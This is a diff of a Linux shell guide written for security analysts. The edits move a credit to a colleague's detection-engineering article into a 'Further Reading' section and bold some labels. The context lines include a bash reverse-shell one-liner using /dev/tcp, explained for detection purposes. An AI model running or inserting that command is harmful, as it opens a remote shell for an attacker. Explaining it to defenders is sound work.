@@ -13,9 +13,6 @@ weight: 4.0
 * Special Characters
 * Practical Examples
 
-**Note**: Some aspects of this article were also covered by my friend and former coworker Madhav Nakar in
-[The detection engineer’s guide to Linux](https://www.zscaler.com/blogs/cybersecurity-best-practices/detection-engineer-guide-to-linux).
-
 ### Common Shells
 
 There are many, many types of shells available to Linux and macOS users, but security analysts often see just a few of the most common:
@@ -59,7 +56,7 @@ There are some standard redirection symbols used across shells:
 
 #### Pipes
 
-Symbol: `|`
+**Symbol**: `|`
 
 Anonymous pipes link STDOUT from one process to STDIN of a second process, and they allow simple tools to accomplish complex tasks.
 See my section on pipes in [The Linux Filesystem](/linux-overview/linux-filesystem/)
@@ -73,7 +70,7 @@ $ cat /var/log/auth.log | grep "root"
 
 #### Output Redirection
 
-Symbols: `>` (overwrite) and `>>` (append)
+**Symbols**: `>` (overwrite) and `>>` (append)
 
 By default, this modifies a process's STDOUT stream (FD 1) from a terminal (usually a `/dev/tty` or `/dev/pts` device)
 to the file specified on the right of the symbol. If a number is prepended to the symbol, the modified descriptor
@@ -93,7 +90,7 @@ $ find / -name '*.conf' 2>/dev/null
 
 #### Input Redirection
 
-Symbols: `<` (input) and `<</<<<` (here-doc)
+**Symbols**: `<` (input) and `<</<<<` (here-doc)
 
 By default, this modifies a process's STDIN stream (FD 0) from a terminal (usually a `/dev/tty` or `/dev/pts` device)
 to the file specified on the right of the symbol. Just like output redirection, if a number is prepended, the
@@ -265,6 +262,11 @@ $ bash -i >& /dev/tcp/10.0.0.1/8080 0>&1
 4. The child now execs the command to create an interactive shell (`bash -i`)
 
 Endpoint telemetry will only show `bash -i` and network connections to the TCP host - not the redirection symbols.
+
+## Further Reading
+
+Some aspects of this article were also covered by my friend and former coworker Madhav Nakar in
+[The detection engineer’s guide to Linux](https://www.zscaler.com/blogs/cybersecurity-best-practices/detection-engineer-guide-to-linux).
 
 ## Sources
 
